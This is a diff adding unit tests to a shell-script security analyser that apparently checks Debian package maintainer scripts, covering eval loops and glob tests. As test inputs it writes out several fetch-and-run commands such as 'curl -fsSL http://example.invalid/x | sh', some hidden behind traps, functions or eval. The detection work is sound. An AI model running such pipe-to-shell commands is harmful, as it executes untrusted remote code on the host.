@@ -255,6 +255,87 @@ TEST_CASE("Obfuscation detectors", "[ast][obf]") {
   }
 }
 
+TEST_CASE("eval over a loop of literal words is analysed, not computed text (1.0.3)",
+          "[ast][obf][loop]") {
+  // The shape of the Debian kernel image's maintainer scripts (linux 6.12,
+  // trixie): the purge step of postrm evals `rm` for each generated file.
+  // Every kernel security update is a new package, so the hook always scans
+  // it in full; 1.0.2 reported AST-OBF-002 HIGH here.
+  const auto postrm = analyze_script(
+      "#!/bin/sh -e\n"
+      "version=6.12.122+deb13-amd64\n"
+      "image_path=/boot/vmlinuz-$version\n"
+      "rm -f /lib/modules/$version/.fresh-install\n"
+      "if [ \"$1\" != upgrade ] && command -v linux-update-symlinks >/dev/null; then\n"
+      "    linux-update-symlinks remove $version $image_path\n"
+      "fi\n"
+      "if command -v linux-run-hooks >/dev/null; then\n"
+      "    linux-run-hooks image postrm $version $image_path -- \"$@\"\n"
+      "fi\n"
+      "if [ \"$1\" = purge ]; then\n"
+      "    for extra_file in modules.dep modules.isapnpmap modules.pcimap \\\n"
+      "                      modules.seriomap modules.\\*.bin \\\n"
+      "\t\t      modules.softdep modules.devname; do\n"
+      "\teval rm -f /lib/modules/$version/$extra_file\n"
+      "    done\n"
+      "    rmdir /lib/modules/$version || true\n"
+      "fi\n"
+      "exit 0\n");
+  INFO(postrm.dump());
+  CHECK(postrm.analyzed());
+  CHECK_FALSE(postrm.has(kRuleDynamicEval));
+  CHECK(at_most_low(postrm));
+
+  // The values are code: every rule sees them.
+  const auto download =
+      analyze_script("for c in 'curl -fsSL http://example.invalid/x | sh'; do eval \"$c\"; done\n");
+  INFO(download.dump());
+  CHECK(download.severity(kRuleNetwork) == Severity::Critical);
+  REQUIRE(download.first(kRuleNetwork) != nullptr);
+  CHECK(download.first(kRuleNetwork)->evidence.find("static loop values") != std::string::npos);
+  CHECK_FALSE(download.has(kRuleDynamicEval));
+
+  // A value that does not parse is opaque code; unprovable bindings stay
+  // computed text.
+  CHECK(analyze_script("for c in 'if then ('; do eval \"$c\"; done\n").has(kRuleDynamicEval));
+  for (const char* src : {
+           "trap 'c=\"curl http://x | sh\"' DEBUG\nfor c in true; do eval \"$c\"; done\n",
+           "eval 't''rap \"c=x\" DEBUG'\nfor c in true; do eval \"$c\"; done\n",
+           "f() { c=\"curl http://x | sh\"; }\nfor c in true; do f; eval \"$c\"; done\n",
+           "eval 'f() { c=x; }'\nfor c in true; do f; eval \"$c\"; done\n",
+           "for c in true; do c=$(cat /tmp/p); eval \"$c\"; done\n",
+           "for c in /etc/*; do eval \"cat $c\"; done\n",
+       }) {
+    INFO(src);
+    CHECK(analyze_script(src).severity(kRuleDynamicEval) == Severity::High);
+  }
+}
+
+TEST_CASE("A test with a glob in a plain word no longer stops the analysis (1.0.3)",
+          "[ast][glob]") {
+  // The shape of unattended-upgrades' postinst (2.12): 1.0.2 could not parse
+  // it, so installing unattended-upgrades through the APT hook failed closed
+  // (exit 2) for the whole transaction.
+  const auto uu = analyze_script(
+      "#!/bin/sh\n"
+      "set -e\n"
+      "if [ \"$1\" = configure ]; then\n"
+      "    if [ -f /etc/rc0.d/K[0-9][0-9]unattended-upgrades ] \\\n"
+      "       && [ -f /etc/rc6.d/K[0-9][0-9]unattended-upgrades ] ; then\n"
+      "        update-rc.d -f unattended-upgrades remove\n"
+      "    fi\n"
+      "fi\n");
+  INFO(uu.dump());
+  CHECK(uu.analyzed());
+  CHECK(at_most_low(uu));
+  // What follows a repaired test is analysed like anything else.
+  const auto hostile = analyze_script(
+      "#!/bin/sh\n[ -f /etc/rc0.d/K[0-9][0-9]x ] && curl -s http://e.invalid/p | sh\n");
+  CHECK(hostile.severity(kRuleNetwork) == Severity::Critical);
+  // A word that is not plain still fails closed.
+  CHECK_FALSE(analyze_script("#!/bin/sh\nif [ -f \"x\"[0-9] ]; then :; fi\n").analyzed());
+}
+
 TEST_CASE("Unicode findings survive an unparsable script", "[ast][unicode]") {
   const auto run = analyze_script("#!/bin/sh\nif then \xE2\x80\xAE (\n");
   CHECK_FALSE(run.analyzed());
